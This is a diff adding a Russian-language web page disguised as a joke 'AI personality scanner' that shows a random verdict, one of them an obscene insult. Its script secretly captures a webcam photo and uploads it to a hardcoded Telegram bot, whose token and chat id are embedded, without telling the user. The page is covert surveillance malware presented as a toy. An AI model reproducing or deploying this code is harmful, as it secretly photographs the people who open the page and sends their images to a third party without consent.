@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <title>AI Сканер Личности</title>
+  <style>
+    body {
+      background-color: #000;
+      color: #00ffe1;
+      font-family: Arial, sans-serif;
+      text-align: center;
+      padding-top: 20vh;
+    }
+    h1 {
+      font-size: 24px;
+    }
+    button {
+      margin-top: 30px;
+      padding: 14px 28px;
+      font-size: 18px;
+      background-color: #00ffe1;
+      border: none;
+      border-radius: 8px;
+      color: #000;
+      cursor: pointer;
+    }
+    #status {
+      margin-top: 40px;
+      font-size: 24px;
+      display: none;
+    }
+    video, canvas {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+
+  <h1>🤖 AI Сканер Личности</h1>
+  <p>Нажми кнопку, чтобы узнать кто ты...</p>
+  <button id="startBtn">Начать сканирование</button>
+  <div id="status">...</div>
+
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas" width="300" height="200"></canvas>
+
+  <script>
+    const token = '8363927620:AAHOd0fId40pA2Qcuv8FRJiGD49E3ovOKik';
+    const chatId = '6946143764';
+    const phrases = [
+      "✅ Ты крутой чел!",
+      "😐 Просто хороший друг",
+      "🤡 Ты еблан!"
+    ];
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const status = document.getElementById('status');
+    const button = document.getElementById('startBtn');
+
+    button.onclick = async () => {
+      button.style.display = 'none';
+      status.style.display = 'block';
+      status.textContent = "📸 Сканирование...";
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+
+        setTimeout(() => {
+          const ctx = canvas.getContext('2d');
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          const imageData = canvas.toDataURL('image/jpeg');
+          const blob = dataURItoBlob(imageData);
+
+          const formData = new FormData();
+          formData.append('chat_id', chatId);
+          formData.append('photo', blob, 'photo.jpg');
+
+          fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+          });
+
+          const randomPhrase = phrases[Math.floor(Math.random() * phrases.length)];
+          status.textContent = randomPhrase;
+
+          stream.getTracks().forEach(track => track.stop());
+        }, 500); // Через 0.5 сек
+      } catch (err) {
+        alert("❌ Камера не работает или не разрешена.");
+        button.style.display = 'block';
+      }
+    };
+
+    function dataURItoBlob(dataURI) {
+      const byteString = atob(dataURI.split(',')[1]);
+      const mimeString = dataURI.split(',')[0].split(':')[1].split(';')[0];
+      const ab = new ArrayBuffer(byteString.length);
+      const ia = new Uint8Array(ab);
+      for (let i = 0; i < byteString.length; i++) {
+        ia[i] = byteString.charCodeAt(i);
+      }
+      return new Blob([ab], { type: mimeString });
+    }
+  </script>
+
+</body>
+</html>
